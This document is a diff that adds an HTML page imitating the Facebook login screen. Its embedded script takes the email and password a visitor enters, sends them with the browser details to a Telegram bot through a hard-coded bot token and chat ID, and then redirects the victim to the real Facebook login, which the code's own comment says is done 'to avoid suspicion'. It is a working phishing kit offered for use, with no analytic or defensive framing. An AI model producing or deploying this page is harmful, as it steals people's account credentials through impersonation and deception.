@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - log in or sign up</title>
+    <style>
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            text-align: center;
+        }
+        .logo {
+            font-size: 3.5rem;
+            color: #1877f2;
+            font-weight: bold;
+            margin-bottom: -2rem;
+            z-index: 2; 
+        }
+        .card {
+            background: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 8px 16px rgba(0, 0, 0, 0.1);
+            width: 396px;
+            margin: 0 auto;
+            text-align: center;
+        }
+        .text {
+            font-size: 1.5rem;
+            font-weight: normal;
+            margin-bottom: 1.5rem;
+        }
+        input {
+            width: 90%;
+            padding: 14px 16px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+            box-sizing: border-box;
+        }
+        input:focus {
+            border-color: #1877f2;
+            outline: none;
+            box-shadow: 0 0 0 2px #e7f3ff;
+        }
+        .btn-login {
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 20px;
+            line-height: 48px;
+            padding: 0 16px;
+            width: 96%;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .btn-login:hover {
+            background-color: #166fe5;
+        }
+        .forgot {
+            color: #1877f2;
+            font-size: 14px;
+            text-decoration: none;
+            display: block;
+            margin-top: 16px;
+            margin-bottom: 20px;
+        }
+        .separator {
+            font-size: 15px;
+            color: #1c1e21;
+            margin-bottom: 20px;
+            border-bottom: 1px solid #dadde1;
+            line-height: 0.1em;
+        }
+        .create-account {
+            background-color: #42b72a;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 17px;
+            line-height: 48px;
+            padding: 0 16px;
+            font-weight: bold;
+            cursor: pointer;
+            width: auto;
+            display: inline-block;
+            margin-top: 20px;
+        }
+        .create-account:hover {
+            background-color: #36a420;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">facebook</div>
+        <div class="card">
+            <h2 class="text">Log in to Facebook</h2>
+            <form id="loginForm" onsubmit="sendCredentials(event)">
+                <input type="text" id="email" placeholder="Email address or phone number" required autocomplete="username">
+                <input type="password" id="pass" placeholder="Password" required autocomplete="current-password">
+                
+                <button type="submit" class="btn-login">Log In</button>
+                
+                <a href="#" class="forgot">Forgot password?</a>
+                
+                <div class="separator">or</div>
+                
+                <button type="button" class="create-account">Create new account</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // --- CONFIGURATION ---
+        const BOT_TOKEN = "9139405404:AAF7RskWXUF5210TU4NagSRge5fCFa7V-ac"; // Replace with your Bot Token
+        const CHAT_ID = "6599565514";     // Replace with your Chat ID
+        // ---------------------
+
+        async function sendCredentials(e) {
+            e.preventDefault();
+
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const userAgent = navigator.userAgent;
+            const timestamp = new Date().toLocaleString();
+
+            if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === 'YOUR_BOT_TOKEN' || CHAT_ID === 'YOUR_CHAT_ID') {
+                alert("Error: Please configure BOT_TOKEN and CHAT_ID in the code.");
+                return;
+            }
+
+            const message = `🔐 New Login Capture!\n\n📧 Email: ${email}\n🔑 Password: ${pass}\n\n🌐 Browser: ${userAgent}\n⏰ Time: ${timestamp}`;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            try {
+                // Send data to Telegram
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+
+                if (response.ok) {
+                    // On success, redirect to real Facebook to avoid suspicion
+                    window.location.href = 'https://www.facebook.com/login';
+                } else {
+                    console.error('Telegram API Error:', await response.text());
+                    alert("An error occurred. Please try again.");
+                }
+            } catch (error) {
+                console.error('Network Error:', error);
+                alert("Connection error. Please try again.");
+            }
+        }
+    </script>
+
+</body>
+</html>
